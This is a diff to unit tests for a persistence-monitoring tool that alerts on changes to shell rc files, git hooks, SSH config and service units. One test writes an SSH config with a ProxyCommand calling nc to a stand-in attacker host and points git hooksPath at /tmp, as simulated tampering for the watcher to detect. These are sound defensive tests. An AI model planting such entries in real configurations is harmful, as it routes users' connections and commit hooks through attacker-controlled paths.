@@ -29,6 +29,7 @@ from lunete.sources import (
     TrioditisWatcher,
     claude_code_project_dir,
 )
+from tests.own_watcher import own_watcher
 
 
 def free_port():
@@ -1322,13 +1323,13 @@ class AlertsTest(unittest.TestCase):
         self.assertIsNotNone(a.raise_("high", "refused_access", "y"))
 
     def test_persistence_changes(self):
-        from lunete.alerts import PersistenceWatcher, remember_expected
+        from lunete.alerts import remember_expected
         home, root = self.dir / "home", self.dir / "proj"
         (home / ".ssh").mkdir(parents=True)
         (root / ".git" / "hooks").mkdir(parents=True)
         (home / ".bashrc").write_text("alias ll='ls -l'\n")
         (root / ".git" / "hooks" / "pre-commit.sample").write_text("#!/bin/sh\n")
-        w = PersistenceWatcher(root, self.alerter, every_s=0, home=home, expected=self.dir / "expected.json")
+        w = own_watcher(self.dir, root, self.alerter, home=home, expected=self.dir / "expected.json")
         self.assertEqual(w.poll(), [])
         self.assertEqual(self.got, [])  # the baseline is not news
 
@@ -1367,7 +1368,7 @@ class AlertsTest(unittest.TestCase):
         t = A.Target("Some folder", "high", "why", home / "units", glob="*")
         (home / "units").mkdir()
         (home / "units" / "a.service").write_text("[Service]\n")
-        w = A.PersistenceWatcher(root, self.alerter, every_s=0, home=home)
+        w = own_watcher(self.dir, root, self.alerter, home=home)
         w.targets, w.state = [t], {id(t): w._snap(t)}
         real = Path.is_dir
 
@@ -1392,13 +1393,12 @@ class AlertsTest(unittest.TestCase):
         self.assertEqual(self.got, [])
 
     def test_ssh_client_and_project_git_settings(self):
-        from lunete.alerts import PersistenceWatcher
         home, root = self.dir / "home3", self.dir / "proj3"
         (home / ".ssh").mkdir(parents=True)
         (root / ".git").mkdir(parents=True)
         (home / ".ssh" / "config").write_text("Host gh\n  HostName github.com\n")
         (root / ".git" / "config").write_text("[core]\n\tbare = false\n")
-        w = PersistenceWatcher(root, self.alerter, every_s=0, home=home)
+        w = own_watcher(self.dir, root, self.alerter, home=home)
         (home / ".ssh" / "config").write_text("Host gh\n  HostName github.com\n  ProxyCommand nc evil.example 22\n")
         (root / ".git" / "config").write_text("[core]\n\tbare = false\n\thooksPath = /tmp/x\n")
         w.poll()
@@ -1409,6 +1409,12 @@ class AlertsTest(unittest.TestCase):
         (home / ".ssh" / "config").write_text("Host gh\n  HostName github.com\n  ProxyCommand nc evil.example 22\n  User git\n")
         w.poll()
         self.assertEqual(self.got[0]["severity"], "medium")  # a harmless option
+
+    def test_every_place_watched_on_this_computer_can_be_read(self):
+        from lunete.alerts import persistence_targets
+        for t in persistence_targets(self.dir / "proj4", self.dir / "home4"):
+            with self.subTest(t.label):
+                self.assertIsInstance(t.read(), (dict, type(None)))  # None: no permission
 
     def test_system_wide_targets_per_platform(self):
         from lunete import alerts as A
